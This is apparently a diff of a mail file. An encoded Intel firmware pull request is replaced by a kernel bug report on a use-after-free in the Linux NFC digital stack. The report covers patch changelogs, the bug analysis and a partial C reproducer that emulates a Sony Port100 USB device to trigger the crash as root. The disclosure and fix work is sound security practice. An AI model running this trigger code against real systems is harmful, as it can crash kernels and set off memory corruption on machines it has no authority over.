-X-MS-Exchange-CrossTenant-AuthSource: DS4PR11MB675443.namprd11.prod.outlook.com
-X-MS-Exchange-CrossTenant-Network-Message-Id: 5821be27-2c67-49c2-a9b5-08df5c5b965b
-X-MS-Exchange-CrossTenant-originalarrivaltime: 17 Dec 2026 16:34:14.3648
- (UTC)
-X-MS-Exchange-CrossTenant-fromentityheader: Hosted
-X-MS-Exchange-CrossTenant-id: 46c98d88-e344-4ed4-8496-4ed7712e255d
-X-MS-Exchange-CrossTenant-mailboxtype: HOSTED
-X-MS-Exchange-CrossTenant-userprincipalname: iihEDWsMzxd5ctvNcDo81Ag6kan9aRIhcifShJkkph5LaJxLK07K1J2eOD74QfKQ73FtpfL7OoV3cCacciJyfb8WVyQgDefYkjY8hGD2vbgCFLye1FQk8If9Tw+y3SGS
-X-MS-Exchange-Transport-CrossTenantHeadersStamped: DS6PR11MB571989
-X-OriginatorOrg: intel.com
+Content-Type: text/plain; charset=UTF-8
+Content-Transfer-Encoding: 8bit
 
-VGhlIGZvbGxvd2luZyBjaGFuZ2VzIHNpbmNlIGNvbW1pdCAxZGJkMTg4YzlmZTczZjE3ZmI1NjY2
-YjBiY2RmZGRkNDEzNzk2ODZkOg0KDQogIE1lcmdlIGJyYW5jaCAnYW1sb2dpYy1zNC12ZGVjJyBp
-bnRvICdtYWluJyAoMjAyNi0xMi0xNyAwMjozMjoxNyArMDAwMCkNCg0KYXJlIGF2YWlsYWJsZSBp
-biB0aGUgR2l0IHJlcG9zaXRvcnkgYXQ6DQoNCiAgaHR0cDovL2dpdC5rZXJuZWwub3JnL3B1Yi9z
-Y20vbGludXgva2VybmVsL2dpdC9pd2x3aWZpL2xpbnV4LWZpcm13YXJlLmdpdCB0YWdzL2l3bHdp
-ZmktZnctMjAyNi0xMi0xNw0KDQpmb3IgeW91IHRvIGZldGNoIGNoYW5nZXMgdXAgdG8gNWY4ZjA3
-MTkxMTEyNWI1Yzk5ZDJkNTViYWZiYWE1ZTM1YTQ2Yjc1NDoNCg0KICBpd2x3aWZpOiBhZGQgQnov
-U2MgRlcgZm9yIGNvcmUyNC4xMDAtMzIgcmVsZWFzZSAoMjAyNi0xMi0xNyAxODoyODowOSArMDIw
-MCkNCg0KLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0t
-LS0tLS0tLS0tLS0tLQ0KaXdsd2lmaS1maXJtd2FyZTogUmVsZWFzZSBjb3JlIDI0LjEwMA0KDQpS
-ZWxhc2UgY29yZTI0LjEwMCBhbmQgdXBkYXRlIHNvbWUgb2YgdGhlIDI0LjkwIGltYWdlcw0KDQot
-LS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS0t
-LS0tLS0tDQpNaXJpIEtvcmVuYmxpdCAoNCk6DQogICAgICBpd2x3aWZpOiBhZGQgQnovU2MgRlcg
-Zm9yIGNvcmUyNC45MC00NTcxMyByZWxlYXNlDQogICAgICBpd2x3aWZpOiB1cGRhdGUgdHkvU28v
-TWEgZmlybXdhcmVzIGZvciBjb3JlMjQuMTAwLTMyIHJlbGVhc2UNCiAgICAgIGl3bHdpZmk6IEFk
-ZCBIci9HZiBmaXJtd2FyZSBmb3IgY29yZTI0LjEwMC0zMiByZWxlYXNlDQogICAgICBpd2x3aWZp
-OiBhZGQgQnovU2MgRlcgZm9yIGNvcmUyNC4xMDAtMzIgcmVsZWFzZQ0KDQogV0hFTkNFICAgICAg
-ICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgICAgIHwgIDQ2ICsrKysrKysrKysrKysrKysr
-Ky0tLS0tLS0tDQogaW50ZWwvaXdsd2lmaS9pd2x3aWZpLWJ6LWIwLWdmLWEwLTEwMC51Y29kZSAg
-IHwgQmluIDE4Mzc1NjAgLT4gMTgzNzY2MCBieXRlcw0KIGludGVsL2l3bHdpZmkvaXdsd2lmaS1i
-ei1iMC1oci1iMC0xMDAudWNvZGUgICB8IEJpbiAxNTg0NzY4IC0+IDE1ODQ3NjggYnl0ZXMNCiBp
-bnRlbC9pd2x3aWZpL2l3bHdpZmktYnotYjAtd2gtYjAtYzEwOS51Y29kZSAgfCBCaW4gMjA0MjI4
-NCAtPiAyMDQyMjg0IGJ5dGVzDQogaW50ZWwvaXdsd2lmaS9pd2x3aWZpLWJ6LWIwLXdoLWIwLWMx
-MTAudWNvZGUgIHwgQmluIDAgLT4gMjA0MTkzNiBieXRlcw0KIGludGVsL2l3bHdpZmkvaXdsd2lm
-aS1nbC1jMC1mbS1jMC1jMTA5LnVjb2RlICB8IEJpbiAyMDc5OTEyIC0+IDIwNzk5MTIgYnl0ZXMN
-CiBpbnRlbC9pd2x3aWZpL2l3bHdpZmktZ2wtYzAtZm0tYzAtYzExMC51Y29kZSAgfCBCaW4gMCAt
-PiAyMDgzNzEyIGJ5dGVzDQogaW50ZWwvaXdsd2lmaS9pd2x3aWZpLW1hLWIwLWdmLWEwLTg5LnVj
-b2RlICAgIHwgQmluIDE3NTMwNjggLT4gMTc1MzA3NiBieXRlcw0KIGludGVsL2l3bHdpZmkvaXds
-d2lmaS1tYS1iMC1nZi1hMC5wbnZtICAgICAgICB8IEJpbiA1NTA3MiAtPiA1NTEyOCBieXRlcw0K
-IGludGVsL2l3bHdpZmkvaXdsd2lmaS1tYS1iMC1nZjQtYTAtODkudWNvZGUgICB8IEJpbiAxNjA1
-MDE2IC0+IDE2MDUxMTYgYnl0ZXMNCiBpbnRlbC9pd2x3aWZpL2l3bHdpZmktbWEtYjAtZ2Y0LWEw
-LnBudm0gICAgICAgfCBCaW4gMjc4MjAgLT4gMjc4MjAgYnl0ZXMNCiBpbnRlbC9pd2x3aWZpL2l3
-bHdpZmktbWEtYjAtaHItYjAtODkudWNvZGUgICAgfCBCaW4gMTUzOTgzNiAtPiAxNTM5ODM2IGJ5
-dGVzDQogaW50ZWwvaXdsd2lmaS9pd2x3aWZpLXNjLWEwLWZtLWMwLWMxMTAudWNvZGUgIHwgQmlu
-IDAgLT4gMjIzMzQ3MiBieXRlcw0KIGludGVsL2l3bHdpZmkvaXdsd2lmaS1zYy1hMC1nZi1hMC0x
-MDAudWNvZGUgICB8IEJpbiAxODExNDg0IC0+IDE4MTE1ODQgYnl0ZXMNCiBpbnRlbC9pd2x3aWZp
-L2l3bHdpZmktc2MtYTAtd2gtYjAtYzEwOS51Y29kZSAgfCBCaW4gMjE0MDc4NCAtPiAyMTQwNzg0
-IGJ5dGVzDQogaW50ZWwvaXdsd2lmaS9pd2x3aWZpLXNjLWEwLXdoLWIwLWMxMTAudWNvZGUgIHwg
-QmluIDAgLT4gMjEzMTcxMiBieXRlcw0KIGludGVsL2l3bHdpZmkvaXdsd2lmaS1zYzItYTAtd2gt
-YjAtYzExMC51Y29kZSB8IEJpbiAwIC0+IDIyNjk1OTIgYnl0ZXMNCiBpbnRlbC9pd2x3aWZpL2l3
-bHdpZmktc28tYTAtZ2YtYTAtODkudWNvZGUgICAgfCBCaW4gMTczNzEwNCAtPiAxNzM3MTEyIGJ5
-dGVzDQogaW50ZWwvaXdsd2lmaS9pd2x3aWZpLXNvLWEwLWdmLWEwLnBudm0gICAgICAgIHwgQmlu
-IDU1MTUyIC0+IDU1MjA4IGJ5dGVzDQogaW50ZWwvaXdsd2lmaS9pd2x3aWZpLXNvLWEwLWdmNC1h
-MC04OS51Y29kZSAgIHwgQmluIDE1OTE5ODQgLT4gMTU5MjA4NCBieXRlcw0KIGludGVsL2l3bHdp
-ZmkvaXdsd2lmaS1zby1hMC1nZjQtYTAucG52bSAgICAgICB8IEJpbiAyNzg2MCAtPiAyNzg2MCBi
-eXRlcw0KIGludGVsL2l3bHdpZmkvaXdsd2lmaS1zby1hMC1oci1iMC04OS51Y29kZSAgICB8IEJp
-biAxNTI3MDA0IC0+IDE1MjcwMDQgYnl0ZXMNCiBpbnRlbC9pd2x3aWZpL2l3bHdpZmktdHktYTAt
-Z2YtYTAtODkudWNvZGUgICAgfCBCaW4gMTY3OTA4MCAtPiAxNjc5MTgwIGJ5dGVzDQogaW50ZWwv
-aXdsd2lmaS9pd2x3aWZpLXR5LWEwLWdmLWEwLnBudm0gICAgICAgIHwgQmluIDU1MDIwIC0+IDU1
-MDIwIGJ5dGVzDQogMjQgZmlsZXMgY2hhbmdlZCwgMzMgaW5zZXJ0aW9ucygrKSwgMTMgZGVsZXRp
-b25zKC0pDQogY3JlYXRlIG1vZGUgMTAwNjQ0IGludGVsL2l3bHdpZmkvaXdsd2lmaS1iei1iMC13
-aC1iMC1jMTEwLnVjb2RlDQogY3JlYXRlIG1vZGUgMTAwNjQ0IGludGVsL2l3bHdpZmkvaXdsd2lm
-aS1nbC1jMC1mbS1jMC1jMTEwLnVjb2RlDQogY3JlYXRlIG1vZGUgMTAwNjQ0IGludGVsL2l3bHdp
-ZmkvaXdsd2lmaS1zYy1hMC1mbS1jMC1jMTEwLnVjb2RlDQogY3JlYXRlIG1vZGUgMTAwNjQ0IGlu
-dGVsL2l3bHdpZmkvaXdsd2lmaS1zYy1hMC13aC1iMC1jMTEwLnVjb2RlDQogY3JlYXRlIG1vZGUg
-MTAwNjQ0IGludGVsL2l3bHdpZmkvaXdsd2lmaS1zYzItYTAtd2gtYjAtYzExMC51Y29kZQ0K
+Hi Linux kernel maintainers,
+
+We found an issue in net/nfc/digital_core.c. The reproducer requires
+root: it uses raw-gadget and driver unbind, which fail from an
+unprivileged user and from a user namespace. Command submission and
+completion on a live device are unchanged by the fix; the behaviour
+change is that shutdown() now completes a pending command, including an
+MD listen on suspend, instead of leaving the chip powered.
+
+This bug is tracked at: https://bugtracker.nebusec.ai/f/822
+
+We will provide detailed information about the bug
+in this email, along with a PoC to trigger it.
+
+Changes in v7:
+- Drop an unrequested trailer at David Heidelberg's request.
+- Reword the MD listen paragraph to describe this commit without
+  version/series wording, and mention the rx_skb cleanup on failed
+  submission (Clashiko).
+- Update the nfc_digital_unregister_device() comment to cover both
+  abort_cmd() and driver removal serialization (Clashiko).
+- Move the new bool declarations in trf7970a_send_cmd() before the
+  existing prefix/len declarations to keep declaration order.
+- v6 Link: https://lore.kernel.org/all/cover.1797233951.git.xuyuqiabc@gmail.com/
+
+Changes in v6:
+- Clashiko (Low): an MD listen is completed by shutdown, not by
+  trf7970a_abort_cmd(); remove() calls shutdown() first, so abort_cmd()
+  only sees PWR_OFF there. Drop the added LISTENING_MD case; a stop-poll
+  during an MD listen therefore still waits for the command timeout, as
+  before this series.
+- v5 Link: https://lore.kernel.org/all/cover.1796826345.git.xuyuqiabc@gmail.com/
+
+Changes in v5:
+- Sashiko/Clashiko (Medium): set ignore_timeout unconditionally in
+  trf7970a_shutdown(), including the RF_OFF/PWR_OFF default path, so a
+  running timeout handler cannot move the state back to IDLE and let a
+  new command re-arm the timeout after remove synchronized it.
+- Complete a command that abort_cmd() left pending in shutdown, clear
+  cb_arg after completion, and guard duplicate completions. This avoids
+  a queue blocked across suspend and skb leaks on remove.
+- Clear a failed send_cmd()/tg_listen() submission so a stale cb_arg is
+  not treated as in-flight, and preserve the original state across the
+  shutdown completion to keep runtime-PM balanced.
+- v4 Link: https://lore.kernel.org/all/cover.1796731134.git.xuyuqiabc@gmail.com/
+
+Changes in v4:
+- Simon Horman: return from trf7970a_issue_eof() after completing the
+  command on an error, so it cannot complete the same digital_cmd twice
+  and re-arm the timeout for a completed command (High).
+- Simon Horman: drop the redundant cancel_delayed_work()/ignore_timeout
+  stores from abort and shutdown; the store in
+  trf7970a_send_upstream() is what protects those paths (Low).
+- v3 Link: https://lore.kernel.org/all/cover.1795253714.git.xuyuqiabc@gmail.com/
+
+Changes in v3:
+- Preserve ignore_timeout when a timeout handler is already running:
+  shutdown and abort must not clear the flag set by the IRQ path (High).
+- Mark the command complete before invoking its callback, and cancel the
+  timeout work before unregister (earlier than v2), so a running timeout
+  handler cannot deliver a second completion into a freed command (High).
+- Document that abort_cmd() may rely on the driver's removal
+  serialization; describe the MD listening behaviour changes for stable
+  backports (Low).
+- v2 Link: https://lore.kernel.org/all/cover.1793112510.git.xuyuqiabc@gmail.com/
+
+Changes in v2:
+- Fix a trf7970a timer/remove race reported by Sashiko and Clashiko
+  (High): the delayed timeout work is now stopped after
+  nfc_digital_unregister_device() instead of before taking trf->lock,
+  so an IRQ or command path cannot re-arm it after shutdown and before
+  the device is freed.
+- Free cmd->resp for a command whose completion work was cancelled, and
+  cmd->req for a command that was never submitted to the driver
+  (Medium).
+- Use READ_ONCE()/WRITE_ONCE() for nfc_dev->shutting_down, which is
+  read under cmd_lock but written under the device lock (Low).
+- Document the unregister-time requirement that abort_cmd() must not
+  leave the completion callback armed or running (Low).
+- v1 Link: https://lore.kernel.org/all/cover.1791172164.git.xuyuqiabc@gmail.com/
+
+This version no longer carries Simon's Reviewed-by from his review of
+v1, because the trf7970a behaviour changed since then. Simon, could you
+review this version?
+
+---- details below ----
+
+Bug details:
+
+nfc_digital_unregister_device() cancels the poll, command, and
+completion work items, then frees every digital_cmd still queued. It
+does not abort a command the driver has already accepted.
+
+Weiming Shi posted a fix for the workqueue re-arm half of this bug in
+July. Sashiko's review of that patch noted that the driver's asynchronous
+completion can still write cmd->resp after the command is freed. This
+version also aborts or quiesces the in-flight driver command and drains its
+completion, so both halves are covered.
+
+digital_wq_cmd() passes that object to the driver as the completion
+argument. digital_send_cmd_complete() later stores the response with
+cmd->resp = resp. Once unregister has freed cmd, that store is a
+use-after-free.
+
+On Port100 the URB handler does not call into the digital stack
+itself. It queues port100_wq_cmd_complete. Disconnect then returns,
+and devm frees struct port100 while that embedded work_struct is
+still active. The log below is the resulting ODEBUG warning, with
+panic_on_warn set; it is trimmed before the middle frames. That work
+would call back into the freed command, which is why keeping it
+active across the free is the first half of the problem.
+
+trf7970a has the same problem through a delayed timeout work and its
+IRQ thread. Its MD listening state was handled by neither abort_cmd()
+nor shutdown(), so shutdown() now completes the pending command through
+cb_arg and switches the RF off, and remove() cancels the timeout work
+before unregister frees anything.
+
+Reproducer:
+
+  make
+  # as root in the guest
+  ./poc.sh
+
+Build the static binary with gcc -O2 -static -o poc poc.c; poc.sh
+loads dummy_hcd and raw_gadget, enables panic_on_warn, and runs it as
+root. It emulates a Sony Port100 on dummy_hcd, brings the NFC device
+up, starts a poll, withholds the in-flight IN_COMM_RF response, and
+unbinds drivers/port100. The log below is from that run, on
+6.6.113-gae5e8e39e063 in a QEMU guest with panic_on_warn=1; we did not
+re-run the reproducer on the base tree of this series.
+
+------BEGIN poc.c------
+#define _GNU_SOURCE
+#include <arpa/inet.h>
+#include <dirent.h>
+#include <errno.h>
+#include <fcntl.h>
+#include <linux/genetlink.h>
+#include <linux/netlink.h>
+#include <linux/nfc.h>
+#include <linux/usb/ch9.h>
+#include <pthread.h>
+#include <sched.h>
+#include <stdbool.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/ioctl.h>
+#include <sys/socket.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+#include <time.h>
+#include <unistd.h>
+
+#ifndef ARRAY_SIZE
+#define ARRAY_SIZE(x) (sizeof(x) / sizeof((x)[0]))
+#endif
+
+#define UDC_NAME_LENGTH_MAX 128
+struct usb_raw_init {
+	uint8_t driver_name[UDC_NAME_LENGTH_MAX];
+	uint8_t device_name[UDC_NAME_LENGTH_MAX];
+	uint8_t speed;
+};
+
+enum usb_raw_event_type {
+	USB_RAW_EVENT_INVALID = 0,
+	USB_RAW_EVENT_CONNECT = 1,
+	USB_RAW_EVENT_CONTROL = 2,
+};
+
+struct usb_raw_event {
+	uint32_t type;
+	uint32_t length;
+	uint8_t data[0];
+};
+
+struct usb_raw_ep_io {
+	uint16_t ep;
+	uint16_t flags;
+	uint32_t length;
+	uint8_t data[0];
+};
+
+#define USB_RAW_IOCTL_INIT _IOW('U', 0, struct usb_raw_init)
+#define USB_RAW_IOCTL_RUN _IO('U', 1)
+#define USB_RAW_IOCTL_EVENT_FETCH _IOR('U', 2, struct usb_raw_event)
+#define USB_RAW_IOCTL_EP0_WRITE _IOW('U', 3, struct usb_raw_ep_io)
+#define USB_RAW_IOCTL_EP0_READ _IOWR('U', 4, struct usb_raw_ep_io)
+#define USB_RAW_IOCTL_EP_ENABLE _IOW('U', 5, struct usb_endpoint_descriptor)
+#define USB_RAW_IOCTL_EP_WRITE _IOW('U', 7, struct usb_raw_ep_io)
+#define USB_RAW_IOCTL_EP_READ _IOWR('U', 8, struct usb_raw_ep_io)
+#define USB_RAW_IOCTL_CONFIGURE _IO('U', 9)
+#define USB_RAW_IOCTL_VBUS_DRAW _IOW('U', 10, uint32_t)
+
+#define USB_MAX_PACKET_SIZE 4096
+struct usb_raw_control_event {
+	struct usb_raw_event inner;
+	struct usb_ctrlrequest ctrl;
+	uint8_t data[USB_MAX_PACKET_SIZE];
+};
+
+struct usb_raw_ep_io_data {
+	struct usb_raw_ep_io inner;
+	uint8_t data[USB_MAX_PACKET_SIZE];
+};
+
+#define NLA_ALIGNTO 4
+#define NLA_ALIGN(len) (((len) + NLA_ALIGNTO - 1) & ~(NLA_ALIGNTO - 1))
+
+static uint16_t le16_checksum_rule(uint16_t value)
+{
+	uint8_t low = (uint8_t)(value & 0xff);
+	uint8_t high = (uint8_t)((value >> 8) & 0xff);
+	return (uint8_t)(~(low + high) + 1);
+}
+
+static uint8_t sum_checksum_rule(const uint8_t *data, size_t len)
+{
+	uint8_t sum = 0;
+	size_t i;
+
+	for (i = 0; i < len; i++)
+		sum += data[i];
+
+	return (uint8_t)(~sum + 1);
+}
+
+struct port100_ctx {
+	int fd;
+	int ep_in;
+	int ep_out;
+	volatile bool configured;
+	volatile bool running;
+	volatile bool saw_in_comm_rf;
+	pthread_mutex_t lock;
+	pthread_cond_t cond;
+};
+
+struct hog_ctx {
+	volatile bool run;
+	int cpu;
+};
+
+static const uint8_t ack_frame[6] = {0x00, 0x00, 0xff, 0x00, 0xff, 0x00};
+
+static int raw_ep0_write(int fd, const void *data, uint32_t len)
+{
+	struct usb_raw_ep_io_data io;
+
+	memset(&io, 0, sizeof(io));
+	io.inner.ep = 0;
+	io.inner.flags = 0;
+	if (len > sizeof(io.data))
+		len = 0;
+	io.inner.length = len;
+	if (len)
+		memcpy(io.data, data, len);
+
+	return ioctl(fd, USB_RAW_IOCTL_EP0_WRITE, &io);
+}
+
+static int raw_ep0_read(int fd, uint32_t len)
+{
+	struct usb_raw_ep_io_data io;
+
+	memset(&io, 0, sizeof(io));
+	io.inner.ep = 0;
+	io.inner.flags = 0;
+	if (len > sizeof(io.data))
+		len = sizeof(io.data);
+	io.inner.length = len;
+
+	return ioctl(fd, USB_RAW_IOCTL_EP0_READ, &io);
+}
+
+static int raw_ep_write(int fd, int ep, const void *data, uint32_t len)
+{
+	struct usb_raw_ep_io_data io;
+
+	memset(&io, 0, sizeof(io));
+	io.inner.ep = ep;
+	io.inner.flags = 0;
+	if (len > sizeof(io.data))
+		len = sizeof(io.data);
+	io.inner.length = len;
+	if (len)
+		memcpy(io.data, data, len);
+
+	return ioctl(fd, USB_RAW_IOCTL_EP_WRITE, &io);
+}
+
+static int raw_ep_read(int fd, int ep, uint8_t *buf, uint32_t *len)
+{
+	struct usb_raw_ep_io_data io;
+	uint32_t in_len = *len;
+	int rv;
+
+	memset(&io, 0, sizeof(io));
+	io.inner.ep = ep;
+	io.inner.flags = 0;
+	if (in_len > sizeof(io.data))
+		in_len = sizeof(io.data);
+	io.inner.length = in_len;
+
+	rv = ioctl(fd, USB_RAW_IOCTL_EP_READ, &io);
+	if (rv < 0)
+		return rv;
+
+	if (io.inner.length > *len)
+		io.inner.length = *len;
+	memcpy(buf, io.data, io.inner.length);
+	*len = io.inner.length;
+
+	return 0;
+}
+
+static int send_ack(struct port100_ctx *ctx)
+{
+	return raw_ep_write(ctx->fd, ctx->ep_in, ack_frame, sizeof(ack_frame));
+}
+
+static size_t build_port100_response(uint8_t cmd, const uint8_t *payload,
+				     size_t payload_len, uint8_t *out,
+				     size_t out_sz)
+{
+	uint16_t datalen;
+	size_t total;
+	uint8_t dsum;
+
+	datalen = (uint16_t)(2 + payload_len);
+	total = 8 + datalen + 2;
+	if (out_sz < total)
+		return 0;
+
+	out[0] = 0x00;
+	out[1] = 0x00;
+	out[2] = 0xff;
+	out[3] = 0xff;
+	out[4] = 0xff;
+	out[5] = (uint8_t)(datalen & 0xff);
+	out[6] = (uint8_t)((datalen >> 8) & 0xff);
+	out[7] = (uint8_t)le16_checksum_rule(datalen);
+	out[8] = 0xd7;
+	out[9] = (uint8_t)(cmd + 1);
+	if (payload_len)
+		memcpy(&out[10], payload, payload_len);
+	dsum = sum_checksum_rule(&out[8], datalen);
+	out[8 + datalen] = dsum;
+	out[8 + datalen + 1] = 0x00;
+
+	return total;
+}
+
+static int send_port100_response(struct port100_ctx *ctx, uint8_t cmd,
+				 const uint8_t *payload, size_t payload_len)
+{
+	uint8_t frame[128];
+	size_t len;
+
+	len = build_port100_response(cmd, payload, payload_len, frame,
+				     sizeof(frame));
+	if (!len)
+		return -EINVAL;
+
+	return raw_ep_write(ctx->fd, ctx->ep_in, frame, (uint32_t)len);
+}
+
+static bool is_out_control_request(const struct usb_ctrlrequest *ctrl)
+{
+	return !(ctrl->bRequestType & USB_DIR_IN);
+}
+
+static void fill_string_desc(uint8_t idx, uint8_t *buf, uint16_t *len)
+{
+	static const uint8_t lang0[] = {0x04, USB_DT_STRING, 0x09, 0x04};
+	const char *s;
+	size_t i;
+	size_t n;
+
+	if (idx == 0) {
+		memcpy(buf, lang0, sizeof(lang0));
+		*len = sizeof(lang0);
+		return;
+	}
+
+	switch (idx) {
+	case 1:
+		s = "Sony";
+		break;
+	case 2:
+		s = "RC-S380";
+		break;
+	case 3:
+		s = "0001";
+		break;
+	default:
+		*len = 0;
+		return;
+	}
+
+	n = strlen(s);
+	buf[0] = (uint8_t)(2 + n * 2);
+	buf[1] = USB_DT_STRING;
+	for (i = 0; i < n; i++) {
+		buf[2 + i * 2] = (uint8_t)s[i];
+		buf[3 + i * 2] = 0;
+	}
+	*len = buf[0];
+}
+
+static int handle_control_event(struct port100_ctx *ctx,
+				const struct usb_ctrlrequest *ctrl)
+{
+	uint16_t w_value = le16toh(ctrl->wValue);
+	uint16_t w_index = le16toh(ctrl->wIndex);
+	uint16_t w_length = le16toh(ctrl->wLength);
+	uint8_t desc_type = (uint8_t)(w_value >> 8);
+	uint8_t desc_idx = (uint8_t)(w_value & 0xff);
+	uint8_t resp[256];
+	uint16_t resp_len = 0;
+	int rv;
+
+	static const struct usb_device_descriptor dev_desc = {
+		.bLength = sizeof(struct usb_device_descriptor),
+		.bDescriptorType = USB_DT_DEVICE,
+		.bcdUSB = 0x0200,
+		.bDeviceClass = 0,
+		.bDeviceSubClass = 0,
+		.bDeviceProtocol = 0,
+		.bMaxPacketSize0 = 64,
+		.idVendor = 0x054c,
+		.idProduct = 0x06c1,
+		.bcdDevice = 0x0001,
+		.iManufacturer = 1,
+		.iProduct = 2,
+		.iSerialNumber = 3,
+		.bNumConfigurations = 1,
+	};
+
+	struct {
+		struct usb_config_descriptor config;
+		struct usb_interface_descriptor intf;
+		struct usb_endpoint_descriptor ep_out;
+		struct usb_endpoint_descriptor ep_in;
+	} __attribute__((packed)) cfg_desc = {
+		.config = {
+			.bLength = sizeof(struct usb_config_descriptor),
+			.bDescriptorType = USB_DT_CONFIG,
+			.wTotalLength = sizeof(cfg_desc),
+			.bNumInterfaces = 1,
+			.bConfigurationValue = 1,
+			.iConfiguration = 0,
+			.bmAttributes = USB_CONFIG_ATT_ONE,
+			.bMaxPower = 50,
+		},
+		.intf = {
+			.bLength = sizeof(struct usb_interface_descriptor),
+			.bDescriptorType = USB_DT_INTERFACE,
+			.bInterfaceNumber = 0,
+			.bAlternateSetting = 0,
+			.bNumEndpoints = 2,
+			.bInterfaceClass = USB_CLASS_VENDOR_SPEC,
+			.bInterfaceSubClass = 0,
+			.bInterfaceProtocol = 0,
+			.iInterface = 0,
+		},
+		.ep_out = {
+			.bLength = sizeof(struct usb_endpoint_descriptor),
+			.bDescriptorType = USB_DT_ENDPOINT,
+			.bEndpointAddress = 0x02,
+			.bmAttributes = USB_ENDPOINT_XFER_BULK,
+			.wMaxPacketSize = 512,
+			.bInterval = 0,
+		},
+		.ep_in = {
+			.bLength = sizeof(struct usb_endpoint_descriptor),
+			.bDescriptorType = USB_DT_ENDPOINT,
+			.bEndpointAddress = 0x81,
+			.bmAttributes = USB_ENDPOINT_XFER_BULK,
+			.wMaxPacketSize = 512,
+			.bInterval = 0,
+		},
+	};
+
+	if ((ctrl->bRequestType & USB_TYPE_MASK) == USB_TYPE_STANDARD) {
+		switch (ctrl->bRequest) {
+		case USB_REQ_GET_DESCRIPTOR:
+			switch (desc_type) {
+			case USB_DT_DEVICE:
+				memcpy(resp, &dev_desc, sizeof(dev_desc));
+				resp_len = sizeof(dev_desc);
+				break;
+			case USB_DT_CONFIG:
+				memcpy(resp, &cfg_desc, sizeof(cfg_desc));
+				resp_len = sizeof(cfg_desc);
+				break;
+			case USB_DT_STRING:
+				fill_string_desc(desc_idx, resp, &resp_len);
+				break;
+			default:
+				resp_len = 0;
+				break;
+			}
+			break;
+		case USB_REQ_SET_CONFIGURATION:
+			if (w_value == 1 && !ctx->configured) {
+				struct usb_endpoint_descriptor ep;
+				uint32_t power = 250;
+
+				ioctl(ctx->fd, USB_RAW_IOCTL_VBUS_DRAW, power);
+				ioctl(ctx->fd, USB_RAW_IOCTL_CONFIGURE, 0);
+
+				memset(&ep, 0, sizeof(ep));
+				ep.bLength = sizeof(ep);
+				ep.bDescriptorType = USB_DT_ENDPOINT;
+				ep.bEndpointAddress = 0x81;
+				ep.bmAttributes = USB_ENDPOINT_XFER_BULK;
+				ep.wMaxPacketSize = htole16(512);
+				ctx->ep_in = ioctl(ctx->fd, USB_RAW_IOCTL_EP_ENABLE, &ep);
+
+				memset(&ep, 0, sizeof(ep));
+				ep.bLength = sizeof(ep);
+				ep.bDescriptorType = USB_DT_ENDPOINT;
+				ep.bEndpointAddress = 0x02;
+				ep.bmAttributes = USB_ENDPOINT_XFER_BULK;
+				ep.wMaxPacketSize = htole16(512);
+				ctx->ep_out = ioctl(ctx->fd, USB_RAW_IOCTL_EP_ENABLE, &ep);
+
+				if (ctx->ep_in >= 0 && ctx->ep_out >= 0)
+					ctx->configured = true;
+			}
+			break;
+		case USB_REQ_GET_INTERFACE:
+			resp[0] = 0;
+			resp_len = 1;
+			break;
+		case USB_REQ_SET_INTERFACE:
+			break;
+		default:
+			break;
+		}
+	}
+
+	if (is_out_control_request(ctrl))
+		rv = raw_ep0_read(ctx->fd, w_length);
+	else {
+		if (resp_len > w_length)
+			resp_len = w_length;
+		rv = raw_ep0_write(ctx->fd, resp, resp_len);
+	}
+
+	(void)w_index;
+	return rv;
+}
+
+static void *bulk_thread_fn(void *arg)
+{
+	struct port100_ctx *ctx = arg;
+	uint8_t inbuf[USB_MAX_PACKET_SIZE];
+	uint8_t payload[16];
+
+	while (ctx->running) {
+		uint32_t len = sizeof(inbuf);
+		int rv;
+		uint8_t cmd;
+
+		rv = raw_ep_read(ctx->fd, ctx->ep_out, inbuf, &len);
+		if (rv < 0) {
+			if (ctx->running)
+				fprintf(stderr, "ep_read failed: %d (%s)\n", errno,
+					strerror(errno));
+			break;
+		}
+
+		if (len < 10)
+			continue;
+		cmd = inbuf[9];
+		fprintf(stderr, "[usb] cmd 0x%02x len=%u\n", cmd, len);
+
+		if (cmd == 0x04) {
+			pthread_mutex_lock(&ctx->lock);
+			ctx->saw_in_comm_rf = true;
+			pthread_cond_broadcast(&ctx->cond);
+			pthread_mutex_unlock(&ctx->lock);
+			fprintf(stderr, "[usb] saw IN_COMM_RF, withholding ack/resp\n");
+			continue;
+		}
+
+		if (send_ack(ctx) < 0) {
+			fprintf(stderr, "send_ack failed: %s\n", strerror(errno));
+			break;
+		}
+
+		switch (cmd) {
+		case 0x28: {
+			uint64_t mask = htobe64(0x3);
+			if (send_port100_response(ctx, cmd, (const uint8_t *)&mask,
+						 sizeof(mask)) < 0)
+				goto out;
+			break;
+		}
+		case 0x20: {
+			uint16_t fw = htole16(0x0101);
+			if (send_port100_response(ctx, cmd, (const uint8_t *)&fw,
+						 sizeof(fw)) < 0)
+				goto out;
+			break;
+		}
+		default:
+			payload[0] = 0x00;
+			if (send_port100_response(ctx, cmd, payload, 1) < 0)
+				goto out;
+			break;
+		}
+	}
+
+out:
+	return NULL;
+}
+
+static int choose_udc(char *out, size_t out_sz)
+{
+	DIR *d;
+	struct dirent *de;
+
+	d = opendir("/sys/class/udc");
+	if (!d)
+		return -1;
+
+	while ((de = readdir(d)) != NULL) {
+		if (de->d_name[0] == '.')
+			continue;
+		if (strncmp(de->d_name, "dummy_udc.", 10) == 0) {
+			snprintf(out, out_sz, "%s", de->d_name);
+			closedir(d);
+			return 0;
+		}
+	}
+
+	closedir(d);
+	return -1;
+}
+
+static int setup_raw_gadget(struct port100_ctx *ctx)
+{
+	struct usb_raw_init arg;
+	char udc_name[128] = {0};
+	int rv;
+
+	ctx->fd = open("/dev/raw-gadget", O_RDWR);
+	if (ctx->fd < 0)
+		return -1;
+
+	if (choose_udc(udc_name, sizeof(udc_name)) < 0)
+		snprintf(udc_name, sizeof(udc_name), "dummy_udc.0");
+
+	memset(&arg, 0, sizeof(arg));
+	strncpy((char *)arg.driver_name, "dummy_udc", sizeof(arg.driver_name) - 1);
+	strncpy((char *)arg.device_name, udc_name, sizeof(arg.device_name) - 1);
+	arg.speed = USB_SPEED_HIGH;
+
